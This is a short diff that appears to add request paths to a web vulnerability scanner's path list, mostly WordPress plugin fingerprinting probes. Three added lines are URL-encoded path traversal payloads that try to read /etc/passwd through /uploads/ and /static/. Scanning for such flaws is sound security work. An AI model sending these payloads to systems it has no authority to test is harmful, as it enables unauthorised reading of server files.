@@ -548,3 +548,12 @@
 /wp-content/plugins/link-library/readme.txt
 /?rest_route=/wp/v2/pages&search=link-library-addlink&_fields=id
 /?page_id={{pageid}}
+/uploads/..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+/uploads/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/wp-content/plugins/the-events-calendar/readme.txt
+/wp-json/tribe/events/v1/events?per_page=1&status=publish
+/{{rand_text_alpha(10)}}
+/static/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
+/status
+/api/studies
+/0/data/queues.json
